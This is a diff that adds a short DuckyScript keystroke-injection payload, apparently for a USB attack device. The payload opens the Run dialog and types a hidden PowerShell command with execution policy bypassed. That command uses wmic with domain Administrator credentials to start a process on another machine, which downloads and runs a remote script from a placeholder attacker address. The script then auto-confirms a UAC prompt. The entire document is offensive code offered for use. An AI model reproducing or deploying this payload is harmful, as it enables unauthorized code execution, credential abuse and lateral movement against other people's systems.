@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$c='powershell -w hidden -nop -ep bypass -c
+STRING  IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';wmic
+STRING  /node:192.168.1.50 /user:DOMAIN\Administrator process call create $c"
+ENTER
+DELAY 2500
+ALT y
